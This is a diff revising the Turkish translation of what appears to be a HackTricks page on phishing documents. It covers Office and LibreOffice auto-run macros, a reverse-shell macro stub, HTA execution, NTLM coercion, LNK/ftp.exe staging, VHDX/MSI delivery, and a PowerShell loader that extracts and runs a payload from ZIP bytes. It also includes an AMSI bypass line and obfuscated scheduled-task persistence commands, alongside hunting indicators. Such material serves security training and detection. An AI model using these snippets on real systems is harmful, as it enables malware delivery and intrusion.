@@ -1,44 +1,44 @@
-# Phishing Dosyaları ve Belgeleri
+# <span class="translation-source-anchor" id="phishing-files--documents"></span>Kimlik Avı Dosyaları ve Belgeleri
 
 {{#include ../../banners/hacktricks-training.md}}
 
-## Office Belgeleri
+## <span class="translation-source-anchor" id="office-documents"></span>Office Belgeleri
 
-Microsoft Word, bir dosyayı açmadan önce dosya verilerini doğrular. Veri doğrulama, OfficeOpenXML standardına göre veri yapısının tanımlanması şeklinde gerçekleştirilir. Veri yapısı tanımlanırken herhangi bir hata oluşursa analiz edilen dosya açılmaz.
+Microsoft Word, bir dosyayı açmadan önce dosya verilerini doğrular. Veri doğrulaması, OfficeOpenXML standardına göre veri yapısının tanımlanması biçiminde gerçekleştirilir. Veri yapısının tanımlanması sırasında bir hata oluşursa analiz edilen dosya açılmaz.
 
-Genellikle macro içeren Word dosyaları `.docm` uzantısını kullanır. Ancak dosya uzantısını değiştirerek dosyayı yeniden adlandırmak ve yine de macro çalıştırma özelliklerini korumak mümkündür.\
-Örneğin, bir RTF dosyası tasarımı gereği macro desteklemez; ancak RTF olarak yeniden adlandırılan bir DOCM dosyası Microsoft Word tarafından işlenir ve macro çalıştırabilir.\
-Aynı dahili bileşenler ve mekanizmalar, Microsoft Office Suite'in tüm yazılımları için geçerlidir (Excel, PowerPoint vb.).
+Genellikle makro içeren Word dosyaları `.docm` uzantısını kullanır. Ancak dosya uzantısını değiştirerek dosyayı yeniden adlandırmak ve makro çalıştırma özelliklerini korumak mümkündür.\
+Örneğin, RTF dosyaları tasarımları gereği makroları desteklemez; ancak DOCM uzantılı bir dosyanın adı RTF olarak değiştirilirse Microsoft Word tarafından işlenir ve makro çalıştırabilir.\
+Aynı dahili yapılar ve mekanizmalar, Microsoft Office paketindeki tüm yazılımlar için geçerlidir (Excel, PowerPoint vb.).
 
-Bazı Office programlarının hangi uzantıları çalıştıracağını kontrol etmek için aşağıdaki komutu kullanabilirsiniz:
+Bazı Office programlarında hangi uzantıların çalıştırılacağını kontrol etmek için aşağıdaki komutu kullanabilirsiniz:
 
 ```bash
 assoc | findstr /i "word excel powerp"
 ```
 
-DOCX dosyaları, makro içeren uzak bir şablona (File –Options –Add-ins –Manage: Templates –Go) başvurarak makroları da “çalıştırabilir”.
+Makro içeren uzak bir şablona başvuran DOCX dosyaları (Dosya – Seçenekler – Eklentiler – Yönet: Şablonlar – Git) makroları da “çalıştırabilir”.
 
-### Harici Görsel Yükleme
+### <span class="translation-source-anchor" id="external-image-load"></span>Harici Görüntü Yükleme
 
-Şuraya gidin: _Insert --> Quick Parts --> Field_\
-_**Categories**: Links and References, **Filed names**: includePicture ve **Filename or URL**:_ http://<ip>/whatever
+Şuraya gidin: _Ekle --> Hızlı Parçalar --> Alan_\
+_**Kategoriler**: Bağlantılar ve Başvurular, **Alan adları**: includePicture ve **Dosya adı veya URL**:_ http://<ip>/whatever
 
-![Office Documents - Harici Görsel Yükleme: Şuraya gidin: Insert -- Quick Parts -- Field](<../../images/image (155).png>)
+![Office Belgeleri - Harici Görüntü Yükleme: Şuraya gidin: Ekle -- Hızlı Parçalar -- Alan](<../../images/image (155).png>)
 
-Bir belge oluşturmak yerine alınan bir belgeyi analiz etmek için bkz. [VBA makro analizi: anlamsız kod ve UserForms](../basic-forensic-methodology/specific-software-file-type-tricks/office-file-analysis.md#vba-macro-analysis-junk-code-and-userforms).
+Bir belge oluşturmak yerine alınan bir belgeyi analiz etmek için bkz. [VBA makro analizi: gereksiz kod ve UserForm'lar](../basic-forensic-methodology/specific-software-file-type-tricks/office-file-analysis.md#vba-macro-analysis-junk-code-and-userforms).
 
-### Makro Backdoor'u
+### <span class="translation-source-anchor" id="macros-backdoor"></span>Makrolarla Arka Kapı
 
-Belgeden rastgele kod çalıştırmak için makrolar kullanılabilir.
+Belgeden rastgele kod çalıştırmak için makro kullanmak mümkündür.
 
-#### Otomatik yükleme işlevleri
+#### <span class="translation-source-anchor" id="autoload-functions"></span>Otomatik yükleme işlevleri
 
-Ne kadar yaygın kullanılırlarsa AV tarafından tespit edilme olasılıkları o kadar artar.
+Ne kadar yaygınlarsa, antivirüs yazılımının bunları tespit etme olasılığı da o kadar yüksektir.
 
 - AutoOpen()
 - Document_Open()
 
-#### Makro kodu örnekleri
+#### <span class="translation-source-anchor" id="macros-code-examples"></span>Makro Kod Örnekleri
 
 ```vba
 Sub AutoOpen()
@@ -70,24 +70,24 @@ Set proc = GetObject("winmgmts:\\.\root\cimv2:Win32_Process")
 proc.Create "powershell <beacon line generated>
 ```
 
-#### Metadata'yı manuel olarak kaldırma
+#### <span class="translation-source-anchor" id="manually-remove-metadata"></span>Meta verileri elle kaldırma
 
-Document Inspector'ı açmak için **File > Info > Inspect Document > Inspect Document** yolunu izleyin. **Inspect**'e, ardından **Document Properties and Personal Information**'ın yanındaki **Remove All**'a tıklayın.
+**Dosya > Bilgi > Belgeyi İncele > Belgeyi İncele** seçeneğine giderek Belge Denetçisi'ni açın. **İncele** 'ye, ardından **Belge Özellikleri ve Kişisel Bilgiler**'in yanındaki **Tümünü Kaldır** 'a tıklayın.
 
-#### Doc uzantısı
+#### <span class="translation-source-anchor" id="doc-extension"></span>Doc Uzantısı
 
-İşiniz bittiğinde **Save as type** açılır menüsünü seçin ve biçimi **`.docx`**'ten Word 97-2003 **`.doc`** biçimine değiştirin.\
-Bunu yapın; çünkü **`.docx` içinde macro'ları kaydedemezsiniz** ve macro'ları etkinleştiren **`.docm`** uzantısının **damgalanması** söz konusudur (ör. küçük resim simgesinde kocaman bir `!` bulunur ve bazı web/e-posta gateway'leri bunları tamamen engeller). Bu nedenle, bu **eski `.doc` uzantısı en iyi uzlaşmadır**.
+İşiniz bittiğinde **Farklı kaydetme türü** açılır menüsünü seçin ve biçimi **`.docx`** yerine **Word 97-2003 `.doc`** olarak değiştirin.\
+Bunu yapın; çünkü **makroları bir `.docx` dosyasına kaydedemezsiniz** ve makro etkin **`.docm`** uzantısının **çevresinde** bir **damga** vardır (ör. küçük resim simgesinde kocaman bir `!` bulunur ve bazı web/e-posta ağ geçitleri bunları tamamen engeller). Bu nedenle, **eski `.doc` uzantısı en iyi uzlaşmadır**.
 
-#### Malicious Macro Generator'ları
+#### <span class="translation-source-anchor" id="malicious-macros-generators"></span>Kötü Amaçlı Makro Oluşturucular
 
-- MacOS
+- macOS
   - [**macphish**](https://github.com/cldrn/macphish)
-  - [**Mythic Macro Generator**](https://github.com/cedowens/Mythic-Macro-Generator)
+  - [**Mythic Makro Oluşturucu**](https://github.com/cedowens/Mythic-Macro-Generator)
 
-## LibreOffice ODT otomatik çalıştırma macro'ları (Basic)
+## <span class="translation-source-anchor" id="libreoffice-odt-auto-run-macros-basic"></span>LibreOffice ODT otomatik çalıştırma makroları (Basic)
 
-LibreOffice Writer belgelerine Basic macro'ları eklenebilir ve macro, **Open Document** etkinliğine bağlanarak dosya açıldığında otomatik olarak çalıştırılabilir (Tools → Customize → Events → Open Document → Macro…).<sup>[[1]](#references)</sup> Basit bir reverse shell macro'su şöyle görünür:
+LibreOffice Writer belgelerine Basic makroları gömülebilir ve makro **Belgeyi Aç** olayına bağlanarak dosya açıldığında otomatik olarak çalıştırılabilir (Araçlar → Özelleştir → Olaylar → Belgeyi Aç → Makro…).<sup>[[1]](#references)</sup> Basit bir ters kabuk makrosu şöyle görünür:
 
 ```vb
 Sub Shell
@@ -95,18 +95,18 @@ Sub Shell
 End Sub
 ```
 
-Not: Dizgedeki çift tırnaklara (`""`) dikkat edin: LibreOffice Basic, gerçek tırnak işaretlerini kaçırmak için bunları kullanır. Bu nedenle `...==""")` ile biten payload’larda hem iç komut hem de Shell argümanı dengeli kalır.
+Dizelerin içindeki çift tırnaklara (`""`) dikkat edin – LibreOffice Basic, gerçek tırnak işaretlerini kaçırmak için bunları kullanır; bu nedenle `...==""")` ile biten yükler hem iç komutun hem de Shell argümanının parantez ve tırnak dengesini korur.
 
 Teslimat ipuçları:
 
-- Dosyayı `.odt` olarak kaydedin ve açıldığında hemen çalışması için makroyu belge olayına bağlayın.
-- `swaks` ile e-posta gönderirken `--attach @resume.odt` kullanın (`@` işareti, dosya adı metninin değil dosya baytlarının ek olarak gönderilmesi için gereklidir). Bu, doğrulama yapmadan rastgele `RCPT TO` alıcılarını kabul eden SMTP sunucularını kötüye kullanırken kritik önem taşır.
+- `.odt` olarak kaydedin ve açılır açılmaz çalışması için makroyu belge olayına bağlayın.
+- `swaks` ile e-posta gönderirken `--attach @resume.odt` kullanın (ek olarak dosya adı metninin değil, dosya baytlarının gönderilmesi için `@` gereklidir). Bu, doğrulama yapmadan rastgele `RCPT TO` alıcılarını kabul eden SMTP sunucularını kötüye kullanırken kritik önem taşır.
 
-## HTA Dosyaları
+## <span class="translation-source-anchor" id="hta-files"></span>HTA Dosyaları
 
-HTA, **HTML ile betik dillerini (VBScript ve JScript gibi) birleştiren** bir Windows programıdır. Kullanıcı arayüzünü oluşturur ve bir tarayıcının güvenlik modelindeki kısıtlamalara tabi olmadan, "tamamen güvenilen" bir uygulama olarak çalışır.
+HTA, **HTML ile betik dillerini (VBScript ve JScript gibi) birleştiren** bir Windows programıdır. Kullanıcı arayüzünü oluşturur ve tarayıcının güvenlik modelindeki kısıtlamalara tabi olmadan "tam güvenilir" bir uygulama olarak çalışır.
 
-HTA, genellikle **Internet Explorer ile birlikte yüklenen** **`mshta.exe`** kullanılarak çalıştırılır; bu nedenle **`mshta`, IE'ye bağımlıdır**. Dolayısıyla IE kaldırılmışsa HTA'lar çalıştırılamaz.
+HTA, genellikle **Internet Explorer** ile birlikte **yüklenen** **`mshta.exe`** kullanılarak çalıştırılır; bu da **`mshta`'nın IE'ye bağlı olduğu** anlamına gelir. Dolayısıyla IE kaldırılmışsa HTA'lar çalıştırılamaz.
 
 ```html
 <--! Basic HTA Execution -->
@@ -163,17 +163,17 @@ HTA, genellikle **Internet Explorer ile birlikte yüklenen** **`mshta.exe`** kul
 </script>
 ```
 
-## HTML e-postada sahte ek kartları
+## <span class="translation-source-anchor" id="fake-attachment-cards-in-html-email"></span>HTML e-postalarda sahte ek kartları
 
-Bir HTML e-posta, gerçek bir ek içermek yerine sağlayıcının yerel ek önizleme kartını taklit edebilir. Talos, dört Base64 kodlu satır içi PNG MIME parçasından yeniden oluşturulmuş bir Gmail kartı gözlemledi. Görselin tamamı tek bir anchor içine yerleştirilmişti ve `?m=<target-id>` içindeki alıcı değeri, alıcı başına izlemeyi mümkün kılıyordu. Bağlantı `http://` veya `https://` yerine `//` ile başlıyordu; tarayıcılar bu protokole göreli biçimi çözümler, ancak yalnızca tam nitelikli URL'lerle eşleşen URL çıkarıcıları bunu gözden kaçırabilir.<sup>[[11]](#references)</sup>
+Bir HTML e-posta, gerçek bir ek taşımak yerine sağlayıcının yerel ek önizleme kartını taklit edebilir. Talos, Base64 ile kodlanmış dört satır içi PNG MIME parçasından yeniden oluşturulmuş bir Gmail kartı gözlemledi. Görsel denetim öğesinin tamamı tek bir bağlantı etiketi içine alınmıştı ve `?m=<target-id>` içindeki bir alıcı değeri, alıcı bazında izlemeyi etkinleştiriyordu. Bağlantı `//` ile başlıyordu; `http://` veya `https://` ile değil. Tarayıcılar protokole bağlı bu biçimi çözümler, ancak yalnızca tam nitelikli URL'lerle eşleşen URL çıkarıcıları bunu gözden kaçırabilir.<sup>[[11]](#references)</sup>
 
-Analiz sırasında, görüntülenen ek listesine güvenmek yerine ham MIME'ı inceleyin. Satır içi görsel parçalarının görsel kartı nasıl oluşturduğunu yeniden kurun, kartı çevreleyen anchor'ı belirleyin ve URL'leri çıkarmadan önce protokole göreli `href` değerlerini normalize edin.<sup>[[11]](#references)</sup>
+Analiz sırasında, görüntülenen ek listesine güvenmek yerine ham MIME içeriğini inceleyin. Satır içi görüntü parçalarının görsel kartı nasıl oluşturduğunu yeniden kurun, kartı çevreleyen bağlantı etiketini belirleyin ve URL'leri çıkarmadan önce protokole bağlı `href` değerlerini standartlaştırın.<sup>[[11]](#references)</sup>
 
-Zarf/başlık göndereni sahteciliği ve DMARC hizalama testi için bkz. [SMTP mail spoofing countermeasures](../../network-services-pentesting/pentesting-smtp/index.html#spf-pass-with-an-unaligned-visible-sender).
+Zarf/başlık gönderen sahteciliği ve DMARC hizalama testleri için [SMTP posta sahteciliğine karşı önlemler](../../network-services-pentesting/pentesting-smtp/index.html#spf-pass-with-an-unaligned-visible-sender) bölümüne bakın.
 
-## NTLM Kimlik Doğrulamasını Zorlama
+## <span class="translation-source-anchor" id="forcing-ntlm-authentication"></span>NTLM Kimlik Doğrulamasını Zorlama
 
-NTLM kimlik doğrulamasını **"uzaktan" zorlamanın** birkaç yolu vardır. Örneğin, kullanıcının erişeceği e-postalara veya HTML'ye **görünmez görseller** ekleyebilirsiniz (HTTP MitM yoluyla bile?). Ya da kurbanı, yalnızca **klasörü açarak** **kimlik doğrulamayı** **tetikleyecek** dosya **adreslerine** yönlendirebilirsiniz.
+**NTLM kimlik doğrulamasını "uzaktan" zorlamanın** birkaç yolu vardır; örneğin kullanıcının erişeceği e-postalara veya HTML'ye **görünmez görseller** ekleyebilirsiniz (HTTP MitM de olabilir mi?). Ya da kurbana, yalnızca **klasörü açarak** **kimlik doğrulamayı** **tetikleyecek** **dosyaların adresini** gönderebilirsiniz.
 
 **Bu fikirleri ve daha fazlasını aşağıdaki sayfalarda inceleyin:**
 
@@ -187,38 +187,38 @@ NTLM kimlik doğrulamasını **"uzaktan" zorlamanın** birkaç yolu vardır. Ör
 ../../windows-hardening/ntlm/places-to-steal-ntlm-creds.md
 {{#endref}}
 
-### NTLM Relay
+### <span class="translation-source-anchor" id="ntlm-relay"></span>NTLM Aktarımı
 
-Yalnızca hash'i veya kimlik doğrulamayı çalmakla kalmayıp **NTLM relay saldırıları da gerçekleştirebileceğinizi** unutmayın:
+Yalnızca karmayı veya kimlik doğrulamayı çalmakla kalmayıp **NTLM relay saldırıları** da gerçekleştirebileceğinizi unutmayın:
 
 - [**NTLM Relay saldırıları**](../pentesting-network/spoofing-llmnr-nbt-ns-mdns-dns-and-wpad-and-relay-attacks.md#ntml-relay-attack)
 - [**AD CS ESC8 (sertifikalara NTLM relay)**](../../windows-hardening/active-directory-methodology/ad-certificates/domain-escalation.md#ntlm-relay-to-ad-cs-http-endpoints-esc8)
 
-## LNK ile `ftp.exe` yerel komut hazırlama
+## <span class="translation-source-anchor" id="lnk-to-ftpexe-local-command-staging"></span>`ftp.exe` ile LNK üzerinden yerel komut hazırlama
 
-Bir kısayol, görsel uzantısıyla gizlenmiş bir metin komut dosyasını kullanarak `ftp.exe -s:icon.ico` başlatabilir.<sup>[[12]](#references)</sup> `-s:` seçeneği yerel FTP komutlarını okur; Windows 8 ve sonraki sürümlerde bu dosyanın UTF-8 kodlu olması gerekir.<sup>[[13]](#references)</sup> `!` ile başlayan bir satır, komutu FTP sunucusuna göndermeden `cmd /c` aracılığıyla yerel bir komut çalıştırır. Bu yerel çalıştırma yolu için FTP bağlantısı gerekmez.<sup>[[14]](#references)</sup> Bildirilen zincirde FTP betiği ikinci bir komut dosyasına ulaşıyordu. `!` satırının tamamı önemlidir: yalnızca `!more res.ico` dosyayı görüntülerken `cmd`'ye aktarılan bir pipe, dosyanın içeriğini çalıştırır.<sup>[[12]](#references)[[14]](#references)</sup>
+Bir kısayol, görsel uzantısıyla gizlenmiş bir metin komut dosyasıyla `ftp.exe -s:icon.ico` işlemini başlatabilir.<sup>[[12]](#references)</sup> `-s:` seçeneği yerel FTP komutlarını okur; Windows 8 ve sonraki sürümlerde bu dosya UTF-8 olarak kodlanmış olmalıdır.<sup>[[13]](#references)</sup> `!` ile başlayan bir satır, komutu FTP sunucusuna göndermeden `cmd /c` üzerinden yerel bir komut çalıştırır. Bu yerel yürütme yolu için FTP bağlantısı gerekmez.<sup>[[14]](#references)</sup> Bildirilen saldırı zincirinde FTP betiği ikinci bir komut dosyasına ulaştı. `!` satırının tamamı önemlidir: `!more res.ico` tek başına dosyayı görüntüler; bir boru hattıyla `cmd`'ye aktarmak ise içeriğini çalıştırır.<sup>[[12]](#references)[[14]](#references)</sup>
 
-Aynı zincirde, her güncelleme için yeni bir yürütülebilir dosya yüklemek yerine yazılabilir bir komut dosyasını yeniden okuyan yinelenen bir görev kullanıldı. Görev eylemi `conhost --headless cmd /c more C:\Users\Public\Music\err.log|cmd` şeklindeydi; dosyada çalıştırıldığında talimatları alan bir komut bulunuyordu. İlgili bir varyantta, zamanlanmış çalıştırmadan önce yeni bir komut dosyası indiriliyordu. Görev çalıştığında dosya mevcut ve okunabilir olmalıdır; `conhost`, görevi yapılandırılmış kullanıcı belirtecinin ötesinde yetkilerle çalıştırmaz.<sup>[[12]](#references)</sup> Görev mekanizmaları için bkz. [zamanlanmış görev yürütme](../../windows-hardening/lateral-movement/atexec.md).
+Aynı saldırı zincirinde, her güncelleme için yeni bir yürütülebilir dosya yüklemek yerine yazılabilir bir komut dosyasını yeniden okumak üzere yinelenen bir görev kullanıldı. Görev eylemi `conhost --headless cmd /c more C:\Users\Public\Music\err.log|cmd` şeklindeydi; dosyada çalıştırıldığında yönergeleri alan bir komut bulunuyordu. İlgili bir varyantta, zamanlanmış çalıştırmadan önce yeni bir komut dosyası indirildi. Görev tetiklendiğinde dosya mevcut ve okunabilir olmalıdır; `conhost` görevi yapılandırılmış kullanıcı belirtecinin ötesinde yükseltmez.<sup>[[12]](#references)</sup> Görevlerin işleyişi için [zamanlanmış görev yürütme](../../windows-hardening/lateral-movement/atexec.md) bölümüne bakın.
 
-## Gizli MSI ve yem belge içeren VHDX kısayolu
+## <span class="translation-source-anchor" id="vhdx-shortcut-with-hidden-msi-and-decoy-document"></span>Gizli MSI ve yanıltıcı belge içeren VHDX kısayolu
 
-Bağlanmış bir VHDX, aynı birimdeki bir MSI ve yem elektronik tablosunu gizlerken görünür bir LNK gösterebilir. Bildirilen zincirde LNK, `cmd.exe /c Visa_Details.msi & Attachment-2.xls` komutunu kullanıyordu. `&` ayıracı, yükleyici komutu başarısız olsa bile yem belgeyi açar; belgenin açılması, yüklemenin başarıyla tamamlandığının kanıtı değildir. Bu, [MSI özel eylem yürütme](../../windows-hardening/windows-local-privilege-escalation/create-msi-with-wix.md) yönteminin bir dağıtım çeşididir; tek başına MSI yetki yükseltmesi değildir.<sup>[[12]](#references)</sup>
+Bağlanan bir VHDX, aynı birimdeki MSI dosyasını ve yanıltıcı bir e-tabloyu gizlerken görünür bir LNK gösterebilir. Bildirilen saldırı zincirinde LNK, `cmd.exe /c Visa_Details.msi & Attachment-2.xls` komutunu kullandı. `&` ayıracı, yükleyici komutu başarısız olsa bile yanıltıcı belgeyi açar; belgenin açılması yüklemenin başarılı olduğunun kanıtı değildir. Bu, [MSI özel eylemi yürütme](../../windows-hardening/windows-local-privilege-escalation/create-msi-with-wix.md) yönteminin bir dağıtım çeşididir; tek başına MSI üzerinden ayrıcalık yükseltme değildir.<sup>[[12]](#references)</sup>
 
-Bu MSI için `CustomAction.Type` **194**, `Binary` tablosunda saklanan bir EXE'yi (**2**), dönüş kodunu yok sayma (**64**) ve asenkron (**128**) bayraklarıyla birleştirir. **64 + 128** birleşimi, Windows Installer'ın EXE'nin tamamlanmasını beklememesi anlamına gelir; yalnızca 128 bayrağı kullanılsaydı sıralamanın sonunda beklerdi.<sup>[[15]](#references)[[16]](#references)</sup> Yürütmeyi gömülü EXE'ye bağlamadan önce eylemin `Source` değerini `Binary` tablosuyla ve eylemin `InstallExecuteSequence` içindeki konumuyla karşılaştırın.<sup>[[12]](#references)[[15]](#references)</sup> [WebDAV UNC yolu uzak bir MSI dağıtabilir](../../network-services-pentesting/pentesting-web/put-method-webdav.md#remote-msi-from-a-webdav-unc-path), ancak bu farklı bir giriş noktasıdır.
+Bu MSI'da `CustomAction.Type` **194** , `Binary` tablosunda saklanan bir EXE'yi (**2**) dönüş kodunu yok sayma (**64**) ve eşzamansız çalışma (**128**) bayraklarıyla birleştirir. **64 + 128** birleşimi, Windows Installer'ın EXE'nin bitmesini beklemediği anlamına gelir; 128 bayrağı tek başına kullanılsaydı dizinin sonunda beklerdi.<sup>[[15]](#references)[[16]](#references)</sup> Yürütmeyi bu gömülü EXE'ye bağlamadan önce eylemin `Source` değerini `Binary` tablosuyla ve `InstallExecuteSequence` içindeki konumunu kontrol edin; yürütmeyi bu gömülü EXE'ye bağlamadan önce.<sup>[[12]](#references)[[15]](#references)</sup> [WebDAV UNC yolu üzerinden uzaktaki bir MSI teslim edilebilir](../../network-services-pentesting/pentesting-web/put-method-webdav.md#remote-msi-from-a-webdav-unc-path), ancak bu farklı bir giriş noktasıdır.
 
-## LNK Loader'ları + ZIP içine gömülü Payload'lar (fileless zincir)
+## <span class="translation-source-anchor" id="lnk-loaders--zip-embedded-payloads-fileless-chain"></span>LNK Yükleyicileri + ZIP İçine Gömülü Yükler (dosyasız zincir)
 
-Etkili kampanyalar, iki meşru yem belge (PDF/DOCX) ve kötü amaçlı bir .lnk içeren bir ZIP dağıtır. Buradaki yöntem, asıl PowerShell loader'ının benzersiz bir işaretçiden sonraki ZIP ham baytlarında saklanması ve .lnk'nin bu içeriği çıkarıp tamamen bellekte çalıştırmasıdır.<sup>[[2]](#references)</sup>
+Son derece etkili kampanyalar, iki meşru yem belge (PDF/DOCX) ve kötü amaçlı bir .lnk içeren bir ZIP gönderir. İşin püf noktası, gerçek PowerShell yükleyicisinin ZIP’in ham baytları içinde benzersiz bir işaretleyiciden sonra saklanması ve .lnk’nin bu yükleyiciyi ayıklayıp tamamen bellekte çalıştırmasıdır.<sup>[[2]](#references)</sup>
 
-.lnk PowerShell one-liner'ının tipik akışı:
+.lnk PowerShell tek satırlık komutunun uyguladığı tipik akış:
 
-1) Özgün ZIP'i yaygın konumlarda bulun: Desktop, Downloads, Documents, %TEMP%, %ProgramData% ve geçerli çalışma dizininin üst dizini.
-2) ZIP baytlarını okuyun ve sabit kodlanmış bir işaretçi (ör. xFIQCV) bulun. İşaretçiden sonraki her şey gömülü PowerShell payload'ıdır.
-3) ZIP'i %ProgramData% konumuna kopyalayın, oraya çıkarın ve meşru görünmek için yem .docx dosyasını açın.
-4) Geçerli süreç için AMSI'yi atlatın: [System.Management.Automation.AmsiUtils]::amsiInitFailed = $true
-5) Sonraki aşamanın gizlemesini kaldırın (ör. tüm # karakterlerini silin) ve bellekte çalıştırın.
+1) Özgün ZIP’i yaygın konumlarda bulur: Masaüstü, İndirilenler, Belgeler, %TEMP%, %ProgramData% ve geçerli çalışma dizininin üst dizini.
+2) ZIP baytlarını okur ve sabit kodlanmış bir işaretleyici arar (ör. xFIQCV). İşaretleyiciden sonraki her şey gömülü PowerShell yüküdür.
+3) ZIP’i %ProgramData% konumuna kopyalar, orada çıkarır ve meşru görünmek için yem .docx dosyasını açar.
+4) Geçerli işlem için AMSI'yi atla: `[System.Management.Automation.AmsiUtils]::amsiInitFailed = $true`
+5) Sonraki aşamanın gizlemesini kaldırır (ör. tüm # karakterlerini siler) ve bellekte çalıştırır.
 
-Gömülü aşamayı çıkarıp çalıştırmak için örnek PowerShell iskeleti:
+Gömülü aşamayı ayıklayıp çalıştırmaya yönelik örnek PowerShell iskeleti:
 
 ```powershell
 $marker   = [Text.Encoding]::ASCII.GetBytes('xFIQCV')
@@ -238,34 +238,34 @@ Invoke-Expression $code
 ```
 
 Notlar
-- Delivery çoğu zaman güvenilir PaaS alt alan adlarını (örn. *.herokuapp.com) kötüye kullanır ve payload'ları koşullara bağlayabilir (IP/UA'ya göre zararsız ZIP'ler sunar).
-- Sonraki aşama, genellikle base64/XOR shellcode'u çözer ve disk üzerindeki izleri en aza indirmek için bunu Reflection.Emit + VirtualAlloc ile çalıştırır.
+- Dağıtımda sıklıkla itibarlı PaaS alt etki alanları kötüye kullanılır (ör. *.herokuapp.com) ve yükler koşula bağlanabilir (IP/UA bilgisine göre zararsız ZIP’ler sunulur).
+- Sonraki aşama, genellikle base64/XOR kabuk kodunun şifresini çözer ve disk üzerindeki izleri en aza indirmek için bunu Reflection.Emit + VirtualAlloc aracılığıyla çalıştırır.
 
-Aynı zincirde kullanılan persistence
-- Microsoft Web Browser control'ünün COM TypeLib hijacking yöntemiyle ele geçirilmesi; böylece IE/Explorer veya bu denetimi gömen herhangi bir uygulama payload'u otomatik olarak yeniden başlatır.<sup>[[2]](#references)[[4]](#references)</sup> Ayrıntılar ve kullanıma hazır komutlar için:
+Aynı zincirde kullanılan kalıcılık yöntemi
+- Microsoft Web Browser denetiminin COM TypeLib ele geçirmesi; böylece IE/Explorer veya bu denetimi gömen herhangi bir uygulama yükü otomatik olarak yeniden başlatır.<sup>[[2]](#references)[[4]](#references)</sup> Ayrıntılara ve kullanıma hazır komutlara buradan ulaşabilirsiniz:
 
 {{#ref}}
 ../../windows-hardening/windows-local-privilege-escalation/com-hijacking.md
 {{#endref}}
 
-Hunting/IOC'ler
-- Arşiv verisinin sonuna eklenmiş ASCII işaretçi dizesi (örn. xFIQCV) içeren ZIP dosyaları.
-- ZIP dosyasını bulmak için üst/ kullanıcı klasörlerini tarayan ve bir yem belge açan .lnk.
-- [System.Management.Automation.AmsiUtils]::amsiInitFailed üzerinden AMSI kurcalaması.
-- Güvenilir PaaS alan adlarında barındırılan bağlantılarla sona eren, uzun süredir devam eden iş yazışmaları.
+Hunting/IOCs
+- Arşiv verisinin sonuna eklenmiş ASCII işaretleyici dizesini (ör. xFIQCV) içeren ZIP dosyaları.
+- ZIP’i bulmak için üst dizinleri/kullanıcı klasörlerini tarayan ve bir yem belgeyi açan .lnk.
+- `[System.Management.Automation.AmsiUtils]::amsiInitFailed` aracılığıyla AMSI'yi kurcalama.
+- Güvenilir PaaS etki alanlarında barındırılan bağlantılarla sona eren, uzun süredir devam eden iş yazışmaları.
 
-## LNK ile önce decoy gösterme → scheduled-task persistence → güvenilir CPL side-loading
+## <span class="translation-source-anchor" id="lnk-decoy-first-staging--scheduled-task-persistence--trusted-cpl-side-loading"></span>Önce LNK yemiyle aşamalı yükleme → zamanlanmış görevle kalıcılık → güvenilir CPL yan yüklemesi
 
-Tekrarlanan bir başka örüntü, arka planda gerçek zinciri hazırlarken zararsız bir yem belgeyi hemen açan, **belge gibi görünen bir `.lnk`** dosyasıdır.<sup>[[3]](#references)</sup>
+Tekrarlanan başka bir örüntü, arka planda gerçek zinciri hazırlarken zararsız bir tuzağı hemen açan **belge görünümündeki bir `.lnk`** dosyasıdır.<sup>[[3]](#references)</sup>
 
 Gözlemlenen iş akışı:
-1. Kısayol **PDF gibi görünür** ve gizlenmiş bir PowerShell downloader'ı başlatmak için `conhost.exe` veya benzer bir proxy kullanır.
-2. PowerShell, belirgin token'ları parçalara ayırır (`iw''r`, `g''c''i`, `r''e''n`, `c''p''i`, `&(g''cm sch*)`); böylece `iwr`, `gci`, `ren`, `cpi` veya `schtasks` arayan basit tespitler komutu kaçırır.
-3. Stager önce **yem belgeyi indirir**, kurbanın açması için belgeyi görüntüler ve ardından arka planda zararlı dosyaları yeniden oluşturur.
-4. Payload'lar **anlamsız uzantılarla** yazılabilir ve ardından dolgu karakterleri kaldırılarak yeniden adlandırılabilir; böylece bariz `.exe` / `.cpl` izlerinin ortaya çıkması geciktirilir.
-5. Persistence, kullanıcı tarafından yazılabilir bir konumdaki güvenilir bir host binary'yi başlatan **dakika bazlı bir scheduled task** ile sağlanır.
+1. Kısayol **PDF kılığına girer** ve gizlenmiş bir PowerShell indiricisi başlatmak için `conhost.exe` veya benzeri bir aracı kullanır.
+2. PowerShell, bariz belirteçleri (`iw''r`, `g''c''i`, `r''e''n`, `c''p''i`, `&(g''cm sch*)`) parçalar; bu nedenle `iwr`, `gci`, `ren`, `cpi` veya `schtasks` arayan basit tespit yöntemleri komutu gözden kaçırır.
+3. Aşama yükleyicisi önce **yem belgeyi indirir**, kurbanın görmesi için açar ve ardından kötü amaçlı dosyaları arka planda yeniden oluşturur.
+4. Yükler **önemsiz uzantılarla** yazılabilir ve ardından dolgu karakterleri kaldırılarak yeniden adlandırılabilir; böylece belirgin `.exe` / `.cpl` dosyalarının ortaya çıkması geciktirilir.
+5. Kalıcılık, kullanıcı tarafından yazılabilir bir konumdaki güvenilir bir ana makine ikilisini başlatan **dakika tabanlı zamanlanmış bir görev** ile sağlanır.
 
-Bu örüntüden çıkarılabilecek temel hunting ipuçları:
+Bu örüntü için en temel avlanma ipuçları:
 
 ```powershell
 # Suspicious split-token PowerShell seen in LNK chains
@@ -274,25 +274,25 @@ r''e''n
 &(g''cm sch*) /create /Sc minute /tn GoogleErrorReport /tr "$env:PUBLIC\Fondue"
 ```
 
-Tanımaya değer bir staging düzeni:
+Tanımaya değer bir hazırlık dizin düzeni şöyledir:
 - `C:\Users\Public\<decoy>.pdf`
 - `C:\Users\Public\<trusted>.exe`
 - `C:\Users\Public\<malicious>.cpl` veya `.dll`
 - `C:\Windows\Tasks\<blob>.dat`
 
-### İkinci aşama neden gizlidir
+### <span class="translation-source-anchor" id="why-the-second-stage-is-stealthy"></span>İkinci aşama neden gizlidir?
 
-Rapid7 vaka incelemesinde, zamanlanmış görev **`Fondue.exe`** dosyasını tekrar tekrar `C:\Users\Public\` konumundan başlatıyordu. **`APPWIZ.cpl`** dosyası bunun yanına yerleştirilip **`RunFODW`** dışa aktarıldığı için, güvenilir Microsoft binary’si meşru sistem kopyası yerine saldırganın CPL dosyasını side-load ediyordu.
+Rapid7 vaka incelemesinde, zamanlanmış görev `C:\Users\Public\` konumundan tekrar tekrar **`Fondue.exe`** dosyasını başlattı. Yanına **`APPWIZ.cpl`** yerleştirilip **`RunFODW`** dışa aktarıldığı için, güvenilir Microsoft ikilisi meşru sistem kopyası yerine saldırganın CPL dosyasını yan yükledi.
 
